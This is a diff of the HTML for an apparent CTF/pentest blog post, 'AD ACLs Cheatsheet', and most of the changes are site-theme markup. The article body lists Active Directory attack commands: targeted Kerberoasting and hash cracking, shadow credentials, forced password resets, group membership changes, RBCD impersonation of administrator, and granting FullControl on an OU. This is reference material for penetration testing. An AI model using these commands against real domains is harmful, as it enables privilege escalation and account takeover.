@@ -1,6 +1,19 @@
-<!DOCTYPE html><html lang="en" data-theme="light"><head><meta charset="UTF-8"><script>if (location.pathname.endsWith('/index.html')) {
-  history.replaceState(history.state, '', location.pathname.slice(0, -10) + location.search + location.hash)
-}</script><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>AD ACLs Cheatsheet | serioton</title><meta name="author" content="serioton"><meta name="copyright" content="serioton"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="Commands for abusing common AD ACLs from linux">
+<!DOCTYPE html>
+<html lang="en" data-appearance="auto" data-view="list">
+
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+  <title>AD ACLs Cheatsheet · serioton</title>
+  <meta name="color-scheme" content="light dark">
+  <meta name="theme-color" content="#f4f6fa">
+  <link rel="canonical" href="https://seriotonctf.github.io/AD-ACLs-Cheatsheet/">
+  <meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg">
+  
+  <link rel="icon" href="/img/cat-icon.png">
+  <link rel="alternate" type="application/atom+xml" title="serioton" href="/atom.xml">
+  
+  <meta name="description" content="Commands for abusing common AD ACLs from linux">
 <meta property="og:type" content="article">
 <meta property="og:title" content="AD ACLs Cheatsheet">
 <meta property="og:url" content="https://seriotonctf.github.io/AD-ACLs-Cheatsheet/">
@@ -18,294 +31,381 @@
 <meta property="article:tag" content="rbcd">
 <meta property="article:tag" content="dcsync">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:image" content="https://seriotonctf.github.io/img/thumbnails/ad-acls-cheatsheet.png"><script type="application/ld+json">{
-  "@context": "https://schema.org",
-  "@type": "BlogPosting",
-  "headline": "AD ACLs Cheatsheet",
-  "description": "Commands for abusing common AD ACLs from linux",
-  "mainEntityOfPage": "https://seriotonctf.github.io/AD-ACLs-Cheatsheet/",
-  "url": "https://seriotonctf.github.io/AD-ACLs-Cheatsheet/",
-  "image": "https://seriotonctf.github.io/img/thumbnails/ad-acls-cheatsheet.svg",
-  "datePublished": "2024-11-19T18:47:00.000Z",
-  "dateModified": "2026-06-23T23:17:21.000Z",
-  "author": [
-    {
-      "@type": "Person",
-      "name": "serioton",
-      "url": "https://seriotonctf.github.io/about/"
-    }
-  ]
-}</script><link rel="shortcut icon" href="/img/iconcat.png"><link rel="canonical" href="https://seriotonctf.github.io/AD-ACLs-Cheatsheet/"><link rel="preconnect" href="//cdn.jsdelivr.net"/><meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg"/><link rel="stylesheet" href="/css/index.css?v=5.7.2"><link rel="stylesheet" href="/vendor/fontawesome/css/all.min.css" media="print" onload="this.media='all'"><noscript><link rel="stylesheet" href="/vendor/fontawesome/css/all.min.css"></noscript><link rel="stylesheet" href="/vendor/fancybox/fancybox.min.css" media="print" onload="this.media='all'"><script>
-    (() => {
-      
-    const saveToLocal = {
-      set: (key, value, ttl) => {
-        try {
-          const data = { value }
-
-          if (ttl != null) {
-            data.expiry = Date.now() + ttl * 86400000
-          }
-
-          localStorage.setItem(key, JSON.stringify(data))
-        } catch (e) {
-          console.error(e)
-        }
-      },
-      get: key => {
-        const itemStr = localStorage.getItem(key)
-        if (!itemStr) return
-
-        try {
-          const data = JSON.parse(itemStr)
-
-          if (data.expiry && Date.now() > data.expiry) {
-            localStorage.removeItem(key)
-            return
-          }
-
-          return data.value
-        } catch {
-          localStorage.removeItem(key)
-        }
-      }
-    }
-
-    const scriptCache = new Map()
-    const cssCache = new Map()
-    window.btf = {
-      saveToLocal,
-      getScript: (url, attr = {}) => {
-        if (scriptCache.has(url)) {
-          return scriptCache.get(url)
-        }
-
-        const promise = new Promise((resolve, reject) => {
-          const script = document.createElement('script')
-
-          script.src = url
-          script.async = true
-
-          for (const key in attr) {
-            script.setAttribute(key, attr[key])
-          }
-
-          script.onload = resolve
-          script.onerror = reject
-
-          document.head.appendChild(script)
-        })
-
-        scriptCache.set(url, promise)
-
-        return promise
-      },
-      getCSS: (url, id) => {
-        if (cssCache.has(url)) {
-          return cssCache.get(url)
-        }
-
-        const promise = new Promise((resolve, reject) => {
-          const link = document.createElement('link')
-
-          link.rel = 'stylesheet'
-          link.href = url
-
-          if (id) {
-            link.id = id
-          }
-
-          link.onload = resolve
-          link.onerror = reject
-
-          document.head.appendChild(link)
-        })
-
-        cssCache.set(url, promise)
-
-        return promise
-      },
-      addGlobalFn: (key, fn, name = false, parent = window) => {
-        if (!false && key.startsWith('pjax')) return
-        const globalFn = parent.globalFn || {}
-        globalFn[key] = globalFn[key] || {}
-        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
-        parent.globalFn = globalFn
-      }
-    }
+<meta name="twitter:image" content="https://seriotonctf.github.io/img/thumbnails/ad-acls-cheatsheet.png">
   
+
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"AD ACLs Cheatsheet","description":"Commands for abusing common AD ACLs from linux","url":"https://seriotonctf.github.io/AD-ACLs-Cheatsheet/","mainEntityOfPage":"https://seriotonctf.github.io/AD-ACLs-Cheatsheet/","datePublished":"2024-11-19T18:47:00.000Z","dateModified":"2026-06-23T23:17:21.000Z","author":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"publisher":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"image":"https://seriotonctf.github.io/img/thumbnails/ad-acls-cheatsheet.svg","keywords":"active directory, acl abuse, shadow credentials, targeted kerberoasting, rbcd, dcsync"}</script>
+
+  <script>
+    (function () {
+      var d = document.documentElement, s = null;
+      d.classList.add('js');
+      try { s = localStorage.getItem('morpho-appearance'); } catch (e) {}
+      var a = s || d.getAttribute('data-appearance');
+      var dark = a === 'dark' || (a === 'auto' && matchMedia('(prefers-color-scheme: dark)').matches);
+      var v = null;
+      try { v = localStorage.getItem('morpho-view'); } catch (e) {}
+      if (v === 'grid' || v === 'list') d.setAttribute('data-view', v);
+      d.setAttribute('data-appearance', a);
+      d.setAttribute('data-theme', dark ? 'dark' : 'light');
+      if (dark) document.querySelector('meta[name="theme-color"]').content = '#0a0e18';
       
-      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
-      const activateDarkMode = () => {
-        document.documentElement.dataset.theme = 'dark'
-        if (metaThemeColor !== null) {
-          metaThemeColor.setAttribute('content', '#0d0d0d')
-        }
-      }
-      const activateLightMode = () => {
-        document.documentElement.dataset.theme = 'light'
-        if (metaThemeColor !== null) {
-          metaThemeColor.setAttribute('content', '#ffffff')
-        }
-      }
+    })();
+  </script>
+  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/bricolage-grotesque-latin.woff2">
+  
+<link rel="stylesheet" href="/css/morpho.css">
 
-      btf.activateDarkMode = activateDarkMode
-      btf.activateLightMode = activateLightMode
-
-      const theme = saveToLocal.get('theme')
+  <style>
+    :root { --accent: #2547d0; }
+    [data-theme="dark"] { --accent: #7d95ff; }
     
-          const mediaQueryDark = window.matchMedia('(prefers-color-scheme: dark)')
-          const mediaQueryLight = window.matchMedia('(prefers-color-scheme: light)')
+    @view-transition { navigation: auto; }
+  </style>
+  <link rel="apple-touch-icon" href="/img/cat-icon-touch.png">
+  
 
-          if (theme === undefined) {
-            if (mediaQueryLight.matches) activateLightMode()
-            else if (mediaQueryDark.matches) activateDarkMode()
-            else {
-              const hour = new Date().getHours()
-              const start = 6
-              const end = 18
-              const isNight =
-                start < end
-                    ? hour < start || hour >= end
-                    : hour >= start || hour < end
-              isNight ? activateDarkMode() : activateLightMode()
-            }
-            mediaQueryDark.addEventListener('change', e => {
-              if (saveToLocal.get('theme') === undefined) {
-                e.matches ? activateDarkMode() : activateLightMode()
-              }
-            })
-          } else {
-            theme === 'light' ? activateLightMode() : activateDarkMode()
-          }
+
+
+
+<meta name="generator" content="Hexo 6.3.0"><script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head>
+
+<body class="is-post">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header" data-header>
+  <div class="header-inner">
+    <a class="brand" href="/" aria-label="serioton">
+      
+<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
+  <defs>
+    <linearGradient id="wing-sheen-h" x1="0" y1="0" x2="1" y2="1">
+      <stop offset="0" stop-color="var(--sheen-a)"/>
+      <stop offset=".55" stop-color="var(--sheen-b)"/>
+      <stop offset="1" stop-color="var(--sheen-c)"/>
+    </linearGradient>
+  </defs>
+  <g fill="url(#wing-sheen-h)">
+    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
+    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
+    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
+    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
+  </g>
+  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
+</svg>
+
+      <span class="brand-name">serioton</span>
+    </a>
+    <nav class="site-nav" aria-label="Primary" data-nav>
+      <ul>
         
+          <li><a href="/">Home</a></li>
+        
+          <li><a href="/categories/cheatsheet/">Cheatsheets</a></li>
+        
+          <li><a href="/archives/">Archives</a></li>
+        
+          <li><a href="/tags/">Tags</a></li>
+        
+          <li><a href="/categories/">Categories</a></li>
+        
+          <li><a href="/about/">About</a></li>
+        
+      </ul>
+    </nav>
+    <div class="header-actions">
       
-      const asideStatus = saveToLocal.get('aside-status')
-      if (asideStatus !== undefined) {
-        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
-      }
+      <button class="search-trigger" type="button" data-search-open>
+        <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
+        <span class="search-trigger-label">Search</span>
+        <kbd class="search-trigger-kbd" data-mod-key aria-hidden="true">Ctrl K</kbd>
+      </button>
+      
+      <button class="icon-btn appearance-btn" type="button" data-appearance-toggle
+              data-label-light="Switch to light" data-label-dark="Switch to dark"
+              aria-label="Color scheme">
+        <span class="ap ap-light"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4" /><path d="M12 2v2" /><path d="M12 20v2" /><path d="m4.93 4.93 1.41 1.41" /><path d="m17.66 17.66 1.41 1.41" /><path d="M2 12h2" /><path d="M20 12h2" /><path d="m6.34 17.66-1.41 1.41" /><path d="m19.07 4.93-1.41 1.41" /></svg></span>
+        <span class="ap ap-dark"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401" /></svg></span>
+      </button>
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-expanded="false" aria-label="Open menu"
+              data-label-open="Open menu" data-label-close="Close menu">
+        <span class="menu-lines" aria-hidden="true"><i></i><i></i></span>
+      </button>
+    </div>
+  </div>
+  <div class="read-progress" data-progress aria-hidden="true"></div>
+</header>
+
+  <main id="main" class="main" tabindex="-1">
     
+    
+<article class="post" style="--h: 324">
+  <header class="post-head has-cover">
+    <div class="post-wash" aria-hidden="true"></div>
+    <div class="wrap post-head-inner">
       
-    const detectApple = () => {
-      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
-        document.documentElement.classList.add('apple')
-      }
-    }
-    detectApple()
-  
-    })()
-  </script><script>const GLOBAL_CONFIG = {
-  root: '/',
-  algolia: undefined,
-  localSearch: {"path":"/search.xml","preload":false,"top_n_per_article":1,"unescape":false,"pagination":{"enable":false,"hitsPerPage":8},"languages":{"hits_empty":"No results found for: ${query}","hits_stats":"${hits} articles found"}},
-  translate: undefined,
-  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":400,"highlightFullpage":false,"highlightMacStyle":false},
-  copy: {
-    success: 'Copy Successful',
-    error: 'Copy Failed',
-    noSupport: 'Browser Not Supported'
-  },
-  relativeDate: {
-    homepage: false,
-    post: false
-  },
-  runtime: '',
-  dateSuffix: {
-    just: 'Just now',
-    min: 'minutes ago',
-    hour: 'hours ago',
-    day: 'days ago',
-    month: 'months ago'
-  },
-  copyright: undefined,
-  lightbox: 'fancybox',
-  Snackbar: undefined,
-  infinitegrid: {
-    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.1/dist/infinitegrid.min.js',
-    buttonText: 'Load More'
-  },
-  isPhotoFigcaption: false,
-  islazyloadPlugin: false,
-  isAnchor: false,
-  percent: {
-    toc: true,
-    rightside: false,
-  },
-  autoDarkmode: true
-}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
-  title: 'AD ACLs Cheatsheet',
-  isHighlightShrink: false,
-  isToc: true,
-  pageType: 'post'
-}</script><script>(function(){var p=location.pathname;if(p.indexOf('/mochi/')===0){try{localStorage.removeItem('blog-theme')}catch(e){}location.replace(p.slice(6)+location.search+location.hash)}})()</script><link rel="preload" as="font" type="font/woff2" href="/fonts/iosevka/iosevka-latin-400-normal.woff2" crossorigin><style>@font-face { font-family: Iosevka; font-style: normal; font-weight: 400; font-display: swap; src: url('/fonts/iosevka/iosevka-latin-400-normal.woff2') format('woff2'); } @font-face { font-family: Iosevka; font-style: normal; font-weight: 700; font-display: swap; src: url('/fonts/iosevka/iosevka-latin-700-normal.woff2') format('woff2'); } @font-face { font-family: Iosevka; font-style: italic; font-weight: 400; font-display: swap; src: url('/fonts/iosevka/iosevka-latin-400-italic.woff2') format('woff2'); } @font-face { font-family: Iosevka; font-style: italic; font-weight: 700; font-display: swap; src: url('/fonts/iosevka/iosevka-latin-700-italic.woff2') format('woff2'); } body, button, input, select, textarea, code, pre, kbd, samp { font-family: Iosevka, monospace; }</style><link rel="preload" as="image" href="/img/site-header.webp" fetchpriority="high"><script defer src="/js/reading.js"></script><link rel="stylesheet" href="/css/polish.css"><link rel="stylesheet" href="/css/reading.css"><meta name="generator" content="Hexo 6.3.0"><link rel="alternate" href="/atom.xml" title="serioton" type="application/atom+xml">
-<script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/site-header.webp);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/cat.webp" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar" loading='lazy'/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">Articles</div><div class="length-num">28</div></a><a href="/tags/"><div class="headline">Tags</div><div class="length-num">84</div></a><a href="/categories/"><div class="headline">Categories</div><div class="length-num">3</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> Home</span></a></div><div class="menus_item"><a class="site-page" href="/categories/cheatsheet/"><i class="fa-fw fas fa-book"></i><span> Cheatsheets</span></a></div><div class="menus_item"><span class="site-page group hide"><i class="fa-fw fas fa-compass"></i><span> Browse</span><i class="fas fa-chevron-down"></i></span><ul class="menus_item_child"><li><a class="site-page child" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> Archives</span></a></li><li><a class="site-page child" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> Tags</span></a></li><li><a class="site-page child" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> Categories</span></a></li></ul></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-heart"></i><span> About</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg fixed" id="page-header" style="background-image: url(/img/site-header.webp);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/img/cat.webp" alt="Logo" loading='lazy'><span class="site-name">serioton</span></a><a class="nav-page-title" href="/"><span class="site-name">AD ACLs Cheatsheet</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  Back to Home</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search" role="button" tabindex="0" aria-label="Search articles" aria-keyshortcuts="/ Control+k Meta+k"><i class="fas fa-search fa-fw"></i><span> Search</span><kbd>/</kbd></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> Home</span></a></div><div class="menus_item"><a class="site-page" href="/categories/cheatsheet/"><i class="fa-fw fas fa-book"></i><span> Cheatsheets</span></a></div><div class="menus_item"><span class="site-page group hide"><i class="fa-fw fas fa-compass"></i><span> Browse</span><i class="fas fa-chevron-down"></i></span><ul class="menus_item_child"><li><a class="site-page child" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> Archives</span></a></li><li><a class="site-page child" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> Tags</span></a></li><li><a class="site-page child" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> Categories</span></a></li></ul></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-heart"></i><span> About</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">AD ACLs Cheatsheet</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">Created</span><time class="post-meta-date-created" datetime="2024-11-19T18:47:00.000Z" title="Created 2024-11-19 18:47:00">2024-11-19</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">Updated</span><time class="post-meta-date-updated" datetime="2026-06-23T23:17:21.000Z" title="Updated 2026-06-23 23:17:21">2026-06-23</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/cheatsheet/">cheatsheet</a></span><span class="post-meta-separator">|</span><span class="read-time"><i class="far fa-clock fa-fw"></i> 1 min read</span></div><div class="meta-secondline"></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content cheatsheet" id="article-container"><h2 id="GenericWrite-on-User"><a href="#GenericWrite-on-User" class="headerlink" title="GenericWrite on User"></a>GenericWrite on User</h2><blockquote>
+        <nav class="crumbs" aria-label="Category">
+          <a style="--cat-l:#0b7f62;--cat-d:#5fd9b0" href="/categories/cheatsheet/">cheatsheet</a>
+        </nav>
+      
+      <h1 class="post-title">AD ACLs Cheatsheet</h1>
+      <p class="post-lede">Commands for abusing common AD ACLs from linux</p>
+      
+<ul class="post-meta">
+  <li><time datetime="2024-11-19T18:47:00.000Z">Nov 19, 2024</time></li>
+  <li class="meta-updated">Updated <time datetime="2026-06-23T23:17:21.000Z">Jun 23, 2026</time></li>
+  <li>1 min read</li>
+  <li class="meta-words">109 words</li>
+</ul>
+
+      
+        <figure class="post-cover"><img src="/img/thumbnails/ad-acls-cheatsheet.svg" alt="" fetchpriority="high"></figure>
+      
+    </div>
+  </header>
+
+  <div class="wrap post-grid">
+    <div class="post-main">
+      <div class="prose" data-prose
+           data-copy="Copy" data-copied="Copied"
+           data-expand="Show all {n} lines" data-collapse="Collapse"
+           data-fold="30"
+           data-code-copy="1"
+           data-lightbox="1">
+        <h2 id="GenericWrite-on-User"><a href="#GenericWrite-on-User" class="headerlink" title="GenericWrite on User"></a>GenericWrite on User</h2><blockquote>
 <p>Update object’s attributes</p>
 </blockquote>
-<h3 id="Targeted-Kerberoasting"><a href="#Targeted-Kerberoasting" class="headerlink" title="Targeted Kerberoasting"></a>Targeted Kerberoasting</h3><figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">targetedKerberoast.py <span class="arg">-d</span> domain <span class="arg">--dc-ip</span> ip <span class="arg">-u</span> username <span class="arg">-p</span> password <span class="arg">--dc-host</span> dc <span class="arg">--request-user</span> target_user</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">hashcat <span class="arg">-m</span> 13100 <span class="arg">-a</span> 0 <span class="var">&lt;hash_file&gt;</span> rockyou.txt <span class="arg">--force</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">john <span class="var">&lt;hash_file&gt;</span> <span class="arg">--wordlist</span>=rockyou.txt</span><br></pre></td></tr></table></figure>
-<h3 id="ShadowCredentials"><a href="#ShadowCredentials" class="headerlink" title="ShadowCredentials"></a>ShadowCredentials</h3><figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">certipy shadow auto <span class="arg">-u</span> username@domain <span class="arg">-p</span> password <span class="arg">-account</span> target_user <span class="arg">-dc-ip</span> ip</span><br></pre></td></tr></table></figure>
+<h3 id="Targeted-Kerberoasting"><a href="#Targeted-Kerberoasting" class="headerlink" title="Targeted Kerberoasting"></a>Targeted Kerberoasting</h3><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">targetedKerberoast.py -d domain --dc-ip ip -u username -p password --dc-host dc --request-user target_user</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">hashcat -m 13100 -a 0 &lt;hash_file&gt; rockyou.txt --force</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">john &lt;hash_file&gt; --wordlist=rockyou.txt</span><br></pre></td></tr></table></div></figure>
+<h3 id="ShadowCredentials"><a href="#ShadowCredentials" class="headerlink" title="ShadowCredentials"></a>ShadowCredentials</h3><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">certipy shadow auto -u username@domain -p password -account target_user -dc-ip ip</span><br></pre></td></tr></table></div></figure>
 <p>Using Kerberos</p>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">certipy shadow auto <span class="arg">-username</span> username@domain <span class="arg">-k</span> <span class="arg">-account</span> target_user <span class="arg">-dc-ip</span> ip</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">certipy shadow auto -username username@domain -k -account target_user -dc-ip ip</span><br></pre></td></tr></table></div></figure>
 <h2 id="GenericALL"><a href="#GenericALL" class="headerlink" title="GenericALL"></a>GenericALL</h2><blockquote>
 <p>Full rights to the object (add users to a group or reset user’s password)</p>
 </blockquote>
-<h3 id="Change-Password"><a href="#Change-Password" class="headerlink" title="Change Password"></a>Change Password</h3><figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">bloodyAD <span class="arg">--host</span> dc <span class="arg">-d</span> domain <span class="arg">-u</span> username <span class="arg">-p</span> password set password target new_password</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">net rpc password <span class="str">&#39;username&#39;</span> <span class="str">&#39;new_password&#39;</span> <span class="arg">-U</span> <span class="str">&#39;domain&#39;</span>/<span class="str">&#39;username&#39;</span>%<span class="str">&#39;hash&#39;</span> <span class="arg">-S</span> <span class="str">&#39;dc&#39;</span> <span class="arg">--pw-nt-hash</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">net rpc password <span class="str">&#39;username&#39;</span> <span class="str">&#39;new_password&#39;</span> <span class="arg">-U</span> <span class="str">&#39;domain&#39;</span>/<span class="str">&#39;username&#39;</span>%<span class="str">&#39;password&#39;</span> <span class="arg">-S</span> <span class="str">&#39;dc&#39;</span></span><br></pre></td></tr></table></figure>
-<h3 id="Add-user-to-a-group"><a href="#Add-user-to-a-group" class="headerlink" title="Add user to a group"></a>Add user to a group</h3><figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">net rpc group addmem target_group username <span class="arg">-U</span> domain/username <span class="arg">-S</span> dc</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">bloodyAD <span class="arg">--host</span> dc <span class="arg">-d</span> domain <span class="arg">-u</span> username <span class="arg">-p</span> password add groupMember target_group target_username</span><br></pre></td></tr></table></figure>
-<h3 id="RBCD"><a href="#RBCD" class="headerlink" title="RBCD"></a>RBCD</h3><figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">rbcd.py <span class="arg">-delegate-from</span> machine_name <span class="arg">-delegate-to</span> target <span class="arg">-dc-ip</span> ip <span class="arg">-action</span> write <span class="str">&#39;domain/username:password&#39;</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">getST.py <span class="arg">-spn</span> <span class="str">&#39;cifs/dc&#39;</span> <span class="arg">-impersonate</span> administrator <span class="arg">-dc-ip</span> ip &#39;domain/machine_name:password</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">export KRB5CCNAME=administrator.ccache</span><br></pre></td></tr></table></figure>
-<h3 id="GenericALL-on-OU"><a href="#GenericALL-on-OU" class="headerlink" title="GenericALL on OU"></a>GenericALL on OU</h3><figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">dacledit.py <span class="arg">-action</span> <span class="str">&#39;write&#39;</span> <span class="arg">-rights</span> <span class="str">&#39;FullControl&#39;</span> <span class="arg">-inheritance</span> <span class="arg">-principal</span> username <span class="arg">-target-dn</span> <span class="str">&#39;OU_DN&#39;</span> domain/username:password</span><br></pre></td></tr></table></figure>
+<h3 id="Change-Password"><a href="#Change-Password" class="headerlink" title="Change Password"></a>Change Password</h3><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">bloodyAD --host dc -d domain -u username -p password set password target new_password</span><br></pre></td></tr></table></div></figure>
